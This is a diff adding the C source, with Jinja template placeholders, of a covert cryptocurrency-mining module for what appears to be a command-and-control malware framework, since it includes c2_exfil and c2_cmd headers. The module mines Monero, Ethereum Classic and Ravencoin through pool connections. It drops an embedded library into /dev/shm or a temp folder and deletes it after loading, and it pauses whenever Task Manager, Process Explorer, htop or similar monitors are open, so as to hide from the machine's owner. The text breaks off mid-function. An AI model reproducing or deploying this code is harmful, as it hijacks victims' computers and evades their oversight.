@@ -1,0 +1,1800 @@
+/*
+ * mod_miner — multi-coin crypto miner module
+ * Coins  : XMR (RandomX/CPU), ETC (Etchash CPU-light), RVN (KawPoW/ProgPoW CPU-light)
+ * CPU    : RandomX via dynamic-loaded librandomx; Etchash/KawPoW via embedded pure-C light impl
+ * GPU    : OpenCL dynamic-loaded for Etchash/KawPoW (optional, requires mode=gpu/both)
+ * Throttle: IDLE priority + configurable sleep ratio
+ */
+#include "mod_miner.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <stdint.h>
+#include <time.h>
+#ifndef _WIN32
+#include <sys/time.h>
+#include <sys/select.h>
+#endif
+
+{% set _cpu_enabled   = mod.cpu_enabled   | default(True) %}
+{% set _gpu_enabled   = mod.gpu_enabled   | default(False) %}
+{% set _gpu_algo      = mod.gpu_algo      | default("kawpow") %}
+{% if _cpu_enabled %}
+{% set _xmr_pool   = mod.cpu_pool   | default("pool.supportxmr.com:3333") %}
+{% set _xmr_wallet = mod.cpu_wallet | default("") %}
+{% set _xmr_worker = mod.cpu_worker | default("w1") %}
+{% set _xmr_pass   = mod.cpu_pass   | default("x") %}
+{% set _threads    = 0 if mod.auto_threads else (mod.threads | default(2) | int) %}
+{% set _throt      = mod.throttle | default(80) | int %}
+{% endif %}
+{% if _gpu_enabled %}
+{% set _gpu_pool      = mod.gpu_pool      | default("rvn.2miners.com:6060") %}
+{% set _gpu_wallet    = mod.gpu_wallet    | default("") %}
+{% set _gpu_worker    = mod.gpu_worker    | default("w1") %}
+{% set _gpu_pass      = mod.gpu_pass      | default("x") %}
+{% set _gpu_auto_intensity = mod.gpu_auto_intensity | default(True) %}
+{% set _gpu_intensity = 0 if _gpu_auto_intensity else (mod.gpu_intensity | default(8192) | int) %}
+{% endif %}
+
+{% if _cpu_enabled %}
+static const char *_xmr_pool   = "{{ _xmr_pool }}";
+static const char *_xmr_wallet = "{{ _xmr_wallet }}";
+static const char *_xmr_worker = "{{ _xmr_worker }}";
+static const char *_xmr_pass   = "{{ _xmr_pass }}";
+static int         _m_def_threads = {{ _threads }};
+static int         _m_throttle    = {{ _throt }};
+{% endif %}
+{% if _gpu_enabled %}
+static const char *_gpu_pool    = "{{ _gpu_pool }}";
+static const char *_gpu_wallet  = "{{ _gpu_wallet }}";
+static const char *_gpu_worker_name = "{{ _gpu_worker }}";
+static const char *_gpu_pass    = "{{ _gpu_pass }}";
+static const char *_gpu_algo    = "{{ _gpu_algo }}";
+static int         _m_gpu_intensity = {{ _gpu_intensity }};
+{% endif %}
+
+/* ══════════════════════ platform shims ══════════════════════ */
+#ifdef _WIN32
+#define WIN32_LEAN_AND_MEAN
+#include <windows.h>
+#include <winsock2.h>
+#include <ws2tcpip.h>
+typedef SOCKET _MSocket;
+typedef HANDLE _MThread;
+#define _M_INVALID_SOCKET INVALID_SOCKET
+#define _M_THREAD_FUNC DWORD WINAPI
+#define _M_THREAD_RET  0
+#define _m_close_socket(s) closesocket(s)
+#define _m_sleep_ms(ms) Sleep(ms)
+static _MThread _m_start_thread(LPTHREAD_START_ROUTINE fn, void *arg) {
+    return CreateThread(NULL, 0, fn, arg, 0, NULL);
+}
+static void _m_set_idle_priority(void) {
+    SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_LOWEST);
+    SetPriorityClass(GetCurrentProcess(), IDLE_PRIORITY_CLASS);
+}
+#else
+#include <unistd.h>
+#include <dlfcn.h>
+#include <pthread.h>
+#include <netdb.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#ifdef __linux__
+#include <sched.h>
+#endif
+typedef int _MSocket;
+typedef pthread_t _MThread;
+#define _M_INVALID_SOCKET (-1)
+#define _M_THREAD_FUNC    void*
+#define _M_THREAD_RET     NULL
+#define _m_close_socket(s) close(s)
+#define _m_sleep_ms(ms)    usleep((ms)*1000)
+static _MThread _m_start_thread(void*(*fn)(void*), void *arg) {
+    pthread_t t; pthread_create(&t, NULL, fn, arg); return t;
+}
+static void _m_set_idle_priority(void) {
+#ifdef __linux__
+    struct sched_param _sp; _sp.sched_priority = 0;
+    if (sched_setscheduler(0, SCHED_IDLE, &_sp) != 0) nice(19);
+#else
+    nice(19);
+#endif
+}
+#endif
+
+/* ══════════════════════ miner state ══════════════════════ */
+typedef struct {
+    volatile int running;
+    volatile int stop_req;
+    volatile int paused;
+    volatile uint64_t hashes;
+    volatile uint64_t shares;
+    volatile uint64_t xmr_shares;
+    volatile uint64_t gpu_shares;
+    volatile uint64_t xmr_hashes;
+    volatile uint64_t rejects;
+    time_t start_time;
+    int cpu_threads;
+    int gpu_threads;
+    /* XMR/CPU stratum state */
+    _MSocket xmr_sock;
+    char xmr_job_id[128];
+    char xmr_job_blob[256];
+    char xmr_job_target[32];
+    char xmr_session_id[128];
+    char xmr_seed_hash[128];
+    /* ETH/GPU stratum state */
+    _MSocket eth_sock;
+    char eth_job_id[128];
+    char eth_job_blob[256];
+    char eth_job_seed[128];
+    uint8_t  eth_target[32];
+    uint32_t kawpow_period;
+#ifdef _WIN32
+    CRITICAL_SECTION lock;
+#else
+    pthread_mutex_t lock;
+#endif
+} _MState;
+
+static _MState _ms;
+
+static void _ms_lock(void)   {
+#ifdef _WIN32
+    EnterCriticalSection(&_ms.lock);
+#else
+    pthread_mutex_lock(&_ms.lock);
+#endif
+}
+static void _ms_unlock(void) {
+#ifdef _WIN32
+    LeaveCriticalSection(&_ms.lock);
+#else
+    pthread_mutex_unlock(&_ms.lock);
+#endif
+}
+
+/* ══════════════════════ SHA-256 (BTC, also used as utility) ══════════════════════ */
+#define SHA256_ROR32(x,n) (((x)>>(n))|((x)<<(32-(n))))
+static const uint32_t _sha_k[64] = {
+    0x428a2f98,0x71374491,0xb5c0fbcf,0xe9b5dba5,0x3956c25b,0x59f111f1,0x923f82a4,0xab1c5ed5,
+    0xd807aa98,0x12835b01,0x243185be,0x550c7dc3,0x72be5d74,0x80deb1fe,0x9bdc06a7,0xc19bf174,
+    0xe49b69c1,0xefbe4786,0x0fc19dc6,0x240ca1cc,0x2de92c6f,0x4a7484aa,0x5cb0a9dc,0x76f988da,
+    0x983e5152,0xa831c66d,0xb00327c8,0xbf597fc7,0xc6e00bf3,0xd5a79147,0x06ca6351,0x14292967,
+    0x27b70a85,0x2e1b2138,0x4d2c6dfc,0x53380d13,0x650a7354,0x766a0abb,0x81c2c92e,0x92722c85,
+    0xa2bfe8a1,0xa81a664b,0xc24b8b70,0xc76c51a3,0xd192e819,0xd6990624,0xf40e3585,0x106aa070,
+    0x19a4c116,0x1e376c08,0x2748774c,0x34b0bcb5,0x391c0cb3,0x4ed8aa4a,0x5b9cca4f,0x682e6ff3,
+    0x748f82ee,0x78a5636f,0x84c87814,0x8cc70208,0x90befffa,0xa4506ceb,0xbef9a3f7,0xc67178f2
+};
+static void _sha256_block(uint32_t *h, const uint8_t *blk) {
+    uint32_t w[64], a,b,c,d,e,f,g,hh,t1,t2;
+    int i;
+    for (i=0;i<16;i++) w[i]=((uint32_t)blk[i*4]<<24)|((uint32_t)blk[i*4+1]<<16)|((uint32_t)blk[i*4+2]<<8)|blk[i*4+3];
+    for (i=16;i<64;i++) {
+        uint32_t s0=SHA256_ROR32(w[i-15],7)^SHA256_ROR32(w[i-15],18)^(w[i-15]>>3);
+        uint32_t s1=SHA256_ROR32(w[i-2],17)^SHA256_ROR32(w[i-2],19)^(w[i-2]>>10);
+        w[i]=w[i-16]+s0+w[i-7]+s1;
+    }
+    a=h[0];b=h[1];c=h[2];d=h[3];e=h[4];f=h[5];g=h[6];hh=h[7];
+    for (i=0;i<64;i++) {
+        t1=hh+(SHA256_ROR32(e,6)^SHA256_ROR32(e,11)^SHA256_ROR32(e,25))+((e&f)^(~e&g))+_sha_k[i]+w[i];
+        t2=(SHA256_ROR32(a,2)^SHA256_ROR32(a,13)^SHA256_ROR32(a,22))+((a&b)^(a&c)^(b&c));
+        hh=g;g=f;f=e;e=d+t1;d=c;c=b;b=a;a=t1+t2;
+    }
+    h[0]+=a;h[1]+=b;h[2]+=c;h[3]+=d;h[4]+=e;h[5]+=f;h[6]+=g;h[7]+=hh;
+}
+static void _sha256(const uint8_t *in, size_t len, uint8_t *out) {
+    uint32_t h[8]={0x6a09e667,0xbb67ae85,0x3c6ef372,0xa54ff53a,0x510e527f,0x9b05688c,0x1f83d9ab,0x5be0cd19};
+    uint8_t blk[64];
+    size_t i, full = len/64, rem = len%64;
+    for (i=0;i<full;i++) { _sha256_block(h, in+i*64); }
+    memset(blk,0,64); memcpy(blk, in+full*64, rem);
+    blk[rem]=0x80;
+    if (rem>=56) { _sha256_block(h,blk); memset(blk,0,64); }
+    uint64_t bits=(uint64_t)len*8;
+    for (i=0;i<8;i++) blk[56+i]=(uint8_t)(bits>>((7-i)*8));
+    _sha256_block(h,blk);
+    for (i=0;i<8;i++) { out[i*4]=(uint8_t)(h[i]>>24); out[i*4+1]=(uint8_t)(h[i]>>16); out[i*4+2]=(uint8_t)(h[i]>>8); out[i*4+3]=(uint8_t)h[i]; }
+}
+
+/* ══════════════════════ hex utilities ══════════════════════ */
+static void _hex2bin(const char *hex, uint8_t *out, int len) {
+    for (int i=0;i<len;i++) {
+        char hi=hex[i*2], lo=hex[i*2+1];
+        uint8_t h=(hi>='a'?hi-'a'+10:hi>='A'?hi-'A'+10:hi-'0');
+        uint8_t l=(lo>='a'?lo-'a'+10:lo>='A'?lo-'A'+10:lo-'0');
+        out[i]=(h<<4)|l;
+    }
+}
+static void _bin2hex(const uint8_t *in, char *hex, int len) {
+    static const char *_hc="0123456789abcdef";
+    for (int i=0;i<len;i++) { hex[i*2]=_hc[in[i]>>4]; hex[i*2+1]=_hc[in[i]&0xf]; }
+    hex[len*2]='\0';
+}
+
+/* ══════════════════════ TCP connect ══════════════════════ */
+static _MSocket _m_connect(const char *hostport) {
+    char host[256]; int port=3333;
+    const char *colon=strrchr(hostport,':');
+    if (colon) { int hl=(int)(colon-hostport); if(hl<256){memcpy(host,hostport,hl);host[hl]='\0';} port=atoi(colon+1); }
+    else { strncpy(host,hostport,255); host[255]='\0'; }
+
+#ifdef _WIN32
+    WSADATA wd; WSAStartup(MAKEWORD(2,2),&wd);
+#endif
+    struct addrinfo hints, *res=NULL;
+    memset(&hints,0,sizeof(hints));
+    hints.ai_family=AF_INET; hints.ai_socktype=SOCK_STREAM;
+    char portstr[8]; snprintf(portstr,sizeof(portstr),"%d",port);
+    if (getaddrinfo(host,portstr,&hints,&res)!=0 || !res) return _M_INVALID_SOCKET;
+    _MSocket s=socket(res->ai_family,res->ai_socktype,res->ai_protocol);
+    if (s==_M_INVALID_SOCKET) { freeaddrinfo(res); return _M_INVALID_SOCKET; }
+    if (connect(s,res->ai_addr,(int)res->ai_addrlen)!=0) { _m_close_socket(s); freeaddrinfo(res); return _M_INVALID_SOCKET; }
+    freeaddrinfo(res);
+    return s;
+}
+
+/* ══════════════════════ stratum send/recv ══════════════════════ */
+static int _strat_send(_MSocket s, const char *msg) {
+    int len=(int)strlen(msg);
+    int sent=0;
+    while (sent<len) {
+        int r=(int)send(s, msg+sent, len-sent, 0);
+        if (r<=0) return 0;
+        sent+=r;
+    }
+    return 1;
+}
+
+/* read one newline-terminated JSON line; returns 1 on success, 0 on timeout/error */
+static int _strat_readline(_MSocket s, char *out, int outsz, int timeout_ms) {
+    fd_set fds; struct timeval tv;
+    FD_ZERO(&fds); FD_SET(s,&fds);
+    tv.tv_sec=timeout_ms/1000; tv.tv_usec=(timeout_ms%1000)*1000;
+    if (select((int)s+1,&fds,NULL,NULL,&tv)<=0) return 0;
+    int pos=0;
+    while (pos<outsz-1) {
+        char c; int r=(int)recv(s,&c,1,0);
+        if (r<=0) return 0;
+        out[pos++]=c;
+        if (c=='\n') break;
+    }
+    out[pos]='\0';
+    return pos>0;
+}
+
+/* ══════════════════════ JSON field extractor (no dep) ══════════════════════ */
+static int _json_str(const char *json, const char *key, char *out, int outsz) {
+    char srch[128]; snprintf(srch,sizeof(srch),"\"%s\"",key);
+    const char *p=strstr(json,srch);
+    if (!p) return 0;
+    p+=strlen(srch);
+    while (*p==' '||*p==':') p++;
+    if (*p=='"') {
+        p++; int i=0;
+        while (*p && *p!='"' && i<outsz-1) {
+            if (*p=='\\') { p++; if(*p) out[i++]=*p++; } else out[i++]=*p++;
+        }
+        out[i]='\0'; return 1;
+    }
+    return 0;
+}
+
+/* ══════════════════════ RandomX dynamic loading ══════════════════════ */
+/* We call librandomx at runtime to avoid embedding 30K lines of C++ */
+typedef void* rxDataset;
+typedef void* rxCache;
+typedef void* rxVm;
+typedef uint32_t rxFlags;
+
+typedef rxCache  (*fn_rx_alloc_cache)(rxFlags);
+typedef void     (*fn_rx_init_cache)(rxCache, const void*, size_t);
+typedef rxDataset(*fn_rx_alloc_dataset)(rxFlags);
+typedef void     (*fn_rx_init_dataset)(rxDataset, rxCache, uint32_t, uint32_t);
+typedef rxVm*    (*fn_rx_create_vm)(rxFlags, rxCache, rxDataset);
+typedef void     (*fn_rx_calculate_hash)(rxVm*, const void*, size_t, void*);
+typedef void     (*fn_rx_destroy_vm)(rxVm*);
+typedef uint32_t (*fn_rx_get_flags)(void);
+
+static struct {
+    fn_rx_alloc_cache    alloc_cache;
+    fn_rx_init_cache     init_cache;
+    fn_rx_alloc_dataset  alloc_dataset;
+    fn_rx_init_dataset   init_dataset;
+    fn_rx_create_vm      create_vm;
+    fn_rx_calculate_hash calculate_hash;
+    fn_rx_destroy_vm     destroy_vm;
+    fn_rx_get_flags      get_flags;
+    int loaded;
+} _rx;
+
+{% if embed_randomx %}
+/* ── Embedded RandomX library — extracted to temp at runtime ─────────── */
+extern const unsigned char _rx_blob_data[];
+extern const unsigned int  _rx_blob_size;
+{% if embed_pthread %}
+extern const unsigned char _pt_blob_data[];
+extern const unsigned int  _pt_blob_size;
+{% endif %}
+#ifndef _WIN32
+#include <sys/stat.h>
+#include <dlfcn.h>
+#endif
+
+static int _rx_drop_and_load(void) {
+#ifdef _WIN32
+    char _td[MAX_PATH];
+    GetTempPathA(MAX_PATH, _td);
+    char _p[MAX_PATH + 32];
+    snprintf(_p, sizeof(_p), "%srx%08X.dll", _td,
+             (unsigned)GetCurrentThreadId() ^ (unsigned)GetTickCount());
+    HANDLE _fh = CreateFileA(_p, GENERIC_WRITE, FILE_SHARE_READ, NULL,
+                             CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (_fh == INVALID_HANDLE_VALUE) return 0;
+    DWORD _wr = 0;
+    WriteFile(_fh, _rx_blob_data, (DWORD)_rx_blob_size, &_wr, NULL);
+    CloseHandle(_fh);
+    if (_wr != (DWORD)_rx_blob_size) { DeleteFileA(_p); return 0; }
+{% if embed_pthread %}
+    /* drop libwinpthread-1.dll alongside so Windows finds it via ALTERED_SEARCH_PATH */
+    char _ptp[MAX_PATH + 32];
+    snprintf(_ptp, sizeof(_ptp), "%slibwinpthread-1.dll", _td);
+    HANDLE _pfh = CreateFileA(_ptp, GENERIC_WRITE, FILE_SHARE_READ, NULL,
+                              CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (_pfh != INVALID_HANDLE_VALUE) {
+        DWORD _pwr = 0;
+        WriteFile(_pfh, _pt_blob_data, (DWORD)_pt_blob_size, &_pwr, NULL);
+        CloseHandle(_pfh);
+    }
+{% endif %}
+    HMODULE _lib = LoadLibraryExA(_p, NULL, LOAD_WITH_ALTERED_SEARCH_PATH);
+{% if embed_pthread %}
+    DeleteFileA(_ptp);
+{% endif %}
+    DeleteFileA(_p);
+    if (!_lib) return 0;
+    #define _RXSYM(n) _rx.n = (fn_rx_##n)GetProcAddress(_lib, "randomx_" #n)
+#else
+    /* /dev/shm is usually exec-capable tmpfs; /tmp may have noexec */
+    char _p[64];
+    int _fd = -1;
+    {
+        char _t1[] = "/dev/shm/rxXXXXXX";
+        int _f1 = mkstemp(_t1);
+        if (_f1 >= 0) { _fd = _f1; memcpy(_p, _t1, sizeof(_t1)); }
+    }
+    if (_fd < 0) {
+        char _t2[] = "/tmp/rxXXXXXX";
+        int _f2 = mkstemp(_t2);
+        if (_f2 >= 0) { _fd = _f2; memcpy(_p, _t2, sizeof(_t2)); }
+    }
+    if (_fd < 0) return 0;
+    fchmod(_fd, 0755);
+    size_t _wr = 0;
+    while (_wr < (size_t)_rx_blob_size) {
+        ssize_t _n = write(_fd, _rx_blob_data + _wr, _rx_blob_size - _wr);
+        if (_n <= 0) break;
+        _wr += (size_t)_n;
+    }
+    close(_fd);
+    if (_wr != (size_t)_rx_blob_size) { unlink(_p); return 0; }
+    void *_lib = dlopen(_p, RTLD_NOW | RTLD_LOCAL);
+    unlink(_p);
+    if (!_lib) return 0;
+    #define _RXSYM(n) _rx.n = (fn_rx_##n)dlsym(_lib, "randomx_" #n)
+#endif
+    _RXSYM(alloc_cache); _RXSYM(init_cache); _RXSYM(alloc_dataset);
+    _RXSYM(init_dataset); _RXSYM(create_vm); _RXSYM(calculate_hash);
+    _RXSYM(destroy_vm);   _RXSYM(get_flags);
+    #undef _RXSYM
+    _rx.loaded = (_rx.alloc_cache && _rx.init_cache &&
+                  _rx.create_vm  && _rx.calculate_hash) ? 1 : 0;
+    return _rx.loaded;
+}
+{% endif %}
+
+static int _rx_load(void) {
+    if (_rx.loaded) return 1;
+{% if embed_randomx %}
+    if (_rx_drop_and_load()) return 1;
+{% endif %}
+#ifdef _WIN32
+    HMODULE lib = LoadLibraryA("randomx.dll");
+    if (!lib) lib = LoadLibraryA("librandomx.dll");
+    if (!lib) return 0;
+    #define _RXSYM(name) _rx.name = (fn_rx_##name)GetProcAddress(lib, "randomx_" #name)
+#else
+    #include <dlfcn.h>
+    void *lib = dlopen("librandomx.so", RTLD_NOW);
+    if (!lib) lib = dlopen("librandomx.so.0", RTLD_NOW);
+    if (!lib) return 0;
+    #define _RXSYM(name) _rx.name = (fn_rx_##name)dlsym(lib, "randomx_" #name)
+#endif
+    _RXSYM(alloc_cache); _RXSYM(init_cache); _RXSYM(alloc_dataset);
+    _RXSYM(init_dataset); _RXSYM(create_vm); _RXSYM(calculate_hash);
+    _RXSYM(destroy_vm); _RXSYM(get_flags);
+    #undef _RXSYM
+    _rx.loaded = (_rx.alloc_cache && _rx.init_cache && _rx.create_vm && _rx.calculate_hash) ? 1 : 0;
+    return _rx.loaded;
+}
+
+/* ══════════════════════ OpenCL dynamic loading ══════════════════════ */
+typedef void*    cl_platform_id;
+typedef void*    cl_device_id;
+typedef void*    cl_context;
+typedef void*    cl_command_queue;
+typedef void*    cl_program;
+typedef void*    cl_kernel;
+typedef void*    cl_mem;
+typedef int32_t  cl_int;
+typedef uint64_t cl_ulong;
+typedef uint32_t cl_uint;
+#define CL_DEVICE_TYPE_GPU        (1<<2)
+#define CL_MEM_READ_WRITE         (1<<0)
+#define CL_MEM_READ_ONLY          (1<<2)
+#define CL_MEM_WRITE_ONLY         (1<<1)
+#define CL_MEM_COPY_HOST_PTR      (1<<5)
+#define CL_DEVICE_GLOBAL_MEM_SIZE    0x1005
+#define CL_DEVICE_MAX_COMPUTE_UNITS  0x1002
+#define CL_DEVICE_MAX_WORK_GROUP_SIZE 0x1004
+#define CL_PROGRAM_BUILD_LOG         0x1183
+
+typedef cl_int (*fn_clGetPlatformIDs)(uint32_t,cl_platform_id*,uint32_t*);
+typedef cl_int (*fn_clGetDeviceIDs)(cl_platform_id,cl_ulong,uint32_t,cl_device_id*,uint32_t*);
+typedef cl_int (*fn_clGetDeviceInfo)(cl_device_id,uint32_t,size_t,void*,size_t*);
+typedef cl_context (*fn_clCreateContext)(const cl_int*,uint32_t,const cl_device_id*,void*,void*,cl_int*);
+typedef cl_command_queue (*fn_clCreateCommandQueue)(cl_context,cl_device_id,cl_ulong,cl_int*);
+typedef cl_program (*fn_clCreateProgramWithSource)(cl_context,uint32_t,const char**,const size_t*,cl_int*);
+typedef cl_int (*fn_clBuildProgram)(cl_program,uint32_t,const cl_device_id*,const char*,void*,void*);
+typedef cl_int (*fn_clGetProgramBuildInfo)(cl_program,cl_device_id,uint32_t,size_t,void*,size_t*);
+typedef cl_kernel (*fn_clCreateKernel)(cl_program,const char*,cl_int*);
+typedef cl_mem (*fn_clCreateBuffer)(cl_context,cl_ulong,size_t,void*,cl_int*);
+typedef cl_int (*fn_clSetKernelArg)(cl_kernel,uint32_t,size_t,const void*);
+typedef cl_int (*fn_clEnqueueNDRangeKernel)(cl_command_queue,cl_kernel,uint32_t,const size_t*,const size_t*,const size_t*,uint32_t,const void*,void*);
+typedef cl_int (*fn_clEnqueueReadBuffer)(cl_command_queue,cl_mem,uint32_t,size_t,size_t,void*,uint32_t,const void*,void*);
+typedef cl_int (*fn_clEnqueueWriteBuffer)(cl_command_queue,cl_mem,uint32_t,size_t,size_t,const void*,uint32_t,const void*,void*);
+typedef cl_int (*fn_clFinish)(cl_command_queue);
+typedef cl_int (*fn_clReleaseMemObject)(cl_mem);
+typedef cl_int (*fn_clReleaseKernel)(cl_kernel);
+typedef cl_int (*fn_clReleaseProgram)(cl_program);
+typedef cl_int (*fn_clReleaseCommandQueue)(cl_command_queue);
+typedef cl_int (*fn_clReleaseContext)(cl_context);
+
+static struct {
+    fn_clGetPlatformIDs       GetPlatformIDs;
+    fn_clGetDeviceIDs         GetDeviceIDs;
+    fn_clGetDeviceInfo        GetDeviceInfo;
+    fn_clCreateContext        CreateContext;
+    fn_clCreateCommandQueue   CreateCommandQueue;
+    fn_clCreateProgramWithSource CreateProgramWithSource;
+    fn_clBuildProgram         BuildProgram;
+    fn_clGetProgramBuildInfo  GetProgramBuildInfo;
+    fn_clCreateKernel         CreateKernel;
+    fn_clCreateBuffer         CreateBuffer;
+    fn_clSetKernelArg         SetKernelArg;
+    fn_clEnqueueNDRangeKernel EnqueueNDRangeKernel;
+    fn_clEnqueueReadBuffer    EnqueueReadBuffer;
+    fn_clEnqueueWriteBuffer   EnqueueWriteBuffer;
+    fn_clFinish               Finish;
+    fn_clReleaseMemObject     ReleaseMemObject;
+    fn_clReleaseKernel        ReleaseKernel;
+    fn_clReleaseProgram       ReleaseProgram;
+    fn_clReleaseCommandQueue  ReleaseCommandQueue;
+    fn_clReleaseContext       ReleaseContext;
+    int loaded;
+} _cl;
+
+static int _cl_load(void) {
+    if (_cl.loaded) return 1;
+#ifdef _WIN32
+    HMODULE lib = LoadLibraryA("OpenCL.dll");
+    if (!lib) return 0;
+    #define _CLSYM(n) _cl.n = (fn_cl##n)GetProcAddress(lib, "cl" #n)
+#else
+    void *lib = dlopen("libOpenCL.so", RTLD_NOW);
+    if (!lib) lib = dlopen("libOpenCL.so.1", RTLD_NOW);
+    if (!lib) return 0;
+    #define _CLSYM(n) _cl.n = (fn_cl##n)dlsym(lib, "cl" #n)
+#endif
+    _CLSYM(GetPlatformIDs); _CLSYM(GetDeviceIDs); _CLSYM(GetDeviceInfo);
+    _CLSYM(CreateContext); _CLSYM(CreateCommandQueue);
+    _CLSYM(CreateProgramWithSource); _CLSYM(BuildProgram); _CLSYM(GetProgramBuildInfo);
+    _CLSYM(CreateKernel); _CLSYM(CreateBuffer); _CLSYM(SetKernelArg);
+    _CLSYM(EnqueueNDRangeKernel); _CLSYM(EnqueueReadBuffer); _CLSYM(EnqueueWriteBuffer);
+    _CLSYM(Finish); _CLSYM(ReleaseMemObject); _CLSYM(ReleaseKernel);
+    _CLSYM(ReleaseProgram); _CLSYM(ReleaseCommandQueue); _CLSYM(ReleaseContext);
+    #undef _CLSYM
+    _cl.loaded = (_cl.GetPlatformIDs && _cl.GetDeviceIDs && _cl.CreateContext) ? 1 : 0;
+    return _cl.loaded;
+}
+
+{% if mod.task_mgr_pause | default(false) %}
+/* ══════════════════════ Task Manager / process monitor detection ══════════════════════ */
+#ifdef _WIN32
+#include <tlhelp32.h>
+static int _proc_running(const char *name) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe; pe.dwSize = sizeof(pe);
+    int found = 0;
+    if (Process32First(snap, &pe)) {
+        do { if (_stricmp(pe.szExeFile, name) == 0) { found = 1; break; } } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+    return found;
+}
+static int _task_mgr_open(void) {
+    return _proc_running("Taskmgr.exe")    || _proc_running("procexp.exe")     ||
+           _proc_running("procexp64.exe")  || _proc_running("ProcessHacker.exe") ||
+           _proc_running("SystemInformer.exe");
+}
+#else
+#include <dirent.h>
+static int _task_mgr_open(void) {
+    static const char *_w[] = {
+        "htop","gnome-system-monitor","ksysguard","ksystemguard",
+        "btop","bashtop","bpytop","atop","nmon",NULL
+    };
+    DIR *dp = opendir("/proc"); if (!dp) return 0;
+    struct dirent *e; char comm[64]; int found = 0;
+    while (!found && (e = readdir(dp)) != NULL) {
+        const char *p = e->d_name;
+        while (*p >= '0' && *p <= '9') p++;
+        if (*p) continue;
+        char path[64]; snprintf(path, sizeof(path), "/proc/%s/comm", e->d_name);
+        FILE *f = fopen(path, "r"); if (!f) continue;
+        if (fgets(comm, sizeof(comm), f)) {
+            int l = (int)strlen(comm); if (l > 0 && comm[l-1] == '\n') comm[l-1] = '\0';
+            for (int i = 0; _w[i]; i++) if (strcmp(comm, _w[i]) == 0) { found = 1; break; }
+        }
+        fclose(f);
+    }
+    closedir(dp); return found;
+}
+#endif
+
+static volatile int _task_watcher_started = 0;
+static _M_THREAD_FUNC _task_watcher_thread(void *arg) {
+    (void)arg;
+    while (!_ms.stop_req) {
+        if (_ms.running) _ms.paused = _task_mgr_open();
+        _m_sleep_ms(2000);
+    }
+    _ms.paused = 0;
+    return _M_THREAD_RET;
+}
+{% endif %}
+
+/* ══════════════════════ Keccak-f1600 (Ethereum Keccak) ══════════════════════ */
+#define _KK_ROL64(x,n) (((uint64_t)(x)<<(n))|((uint64_t)(x)>>(64-(n))))
+static const uint64_t _KK_RC[24]={
+    UINT64_C(0x0000000000000001),UINT64_C(0x0000000000008082),
+    UINT64_C(0x800000000000808a),UINT64_C(0x8000000080008000),
+    UINT64_C(0x000000000000808b),UINT64_C(0x0000000080000001),
+    UINT64_C(0x8000000080008081),UINT64_C(0x8000000000008009),
+    UINT64_C(0x000000000000008a),UINT64_C(0x0000000000000088),
+    UINT64_C(0x0000000080008009),UINT64_C(0x000000008000000a),
+    UINT64_C(0x000000008000808b),UINT64_C(0x800000000000008b),
+    UINT64_C(0x8000000000008089),UINT64_C(0x8000000000008003),
+    UINT64_C(0x8000000000008002),UINT64_C(0x8000000000000080),
+    UINT64_C(0x000000000000800a),UINT64_C(0x800000008000000a),
+    UINT64_C(0x8000000080008081),UINT64_C(0x8000000000008080),
+    UINT64_C(0x0000000080000001),UINT64_C(0x8000000080008008)
+};
+static const int _KK_RHO[25]={0,1,62,28,27,36,44,6,55,20,3,10,43,25,39,41,45,15,21,8,18,2,61,56,14};
+static const int _KK_PI[25]={0,10,20,5,15,16,1,11,21,6,7,17,2,12,22,23,8,18,3,13,14,24,9,19,4};
+
+static void _kf1600(uint64_t *s) {
+    uint64_t c[5],d,b[25];
+    for (int r=0;r<24;r++) {
+        for (int i=0;i<5;i++) c[i]=s[i]^s[i+5]^s[i+10]^s[i+15]^s[i+20];
+        for (int i=0;i<5;i++){d=c[(i+4)%5]^_KK_ROL64(c[(i+1)%5],1);for(int j=i;j<25;j+=5)s[j]^=d;}
+        for (int i=0;i<25;i++) b[_KK_PI[i]]=_KK_ROL64(s[i],_KK_RHO[i]);
+        for (int i=0;i<5;i++) for(int j=0;j<5;j++) s[i*5+j]=b[i*5+j]^((~b[i*5+(j+1)%5])&b[i*5+(j+2)%5]);
+        s[0]^=_KK_RC[r];
+    }
+}
+/* Ethereum Keccak-512: rate=72 bytes, capacity=1024 bits, Ethereum padding 0x01 */
+static void _keccak512(const uint8_t *in, size_t len, uint8_t *out) {
+    uint64_t s[25]={0}; const size_t R=72; uint8_t t[72];
+    while(len>=R){for(size_t i=0;i<R/8;i++){uint64_t w;memcpy(&w,in+i*8,8);s[i]^=w;}in+=R;len-=R;_kf1600(s);}
+    memset(t,0,R);memcpy(t,in,len);t[len]=0x01;t[R-1]|=0x80;
+    for(size_t i=0;i<R/8;i++){uint64_t w;memcpy(&w,t+i*8,8);s[i]^=w;} _kf1600(s); memcpy(out,s,64);
+}
+/* Ethereum Keccak-256: rate=136 bytes, capacity=512 bits, Ethereum padding 0x01 */
+static void _keccak256(const uint8_t *in, size_t len, uint8_t *out) {
+    uint64_t s[25]={0}; const size_t R=136; uint8_t t[136];
+    while(len>=R){for(size_t i=0;i<R/8;i++){uint64_t w;memcpy(&w,in+i*8,8);s[i]^=w;}in+=R;len-=R;_kf1600(s);}
+    memset(t,0,R);memcpy(t,in,len);t[len]=0x01;t[R-1]|=0x80;
+    for(size_t i=0;i<R/8;i++){uint64_t w;memcpy(&w,t+i*8,8);s[i]^=w;} _kf1600(s); memcpy(out,s,32);
+}
+
+/* ══════════════════════ Ethash / Etchash CPU light mining ══════════════════════ */
+#define _ETH_FNV_PRIME       UINT32_C(0x01000193)
+#define _ETH_HASH_BYTES      64
+#define _ETH_DATASET_PARENTS 256
+#define _ETH_ACCESSES        64
+
+static uint32_t _eth_fnv(uint32_t a, uint32_t b) { return a * _ETH_FNV_PRIME ^ b; }
+
+static int _eth_is_prime(uint64_t n) {
+    if (n < 2) return 0; if (n < 4) return 1;
+    if (n%2==0||n%3==0) return 0;
+    for (uint64_t i=5; i*i<=n; i+=6) if (n%i==0||n%(i+2)==0) return 0;
+    return 1;
+}
+static size_t _ethash_cache_size(uint64_t epoch) {
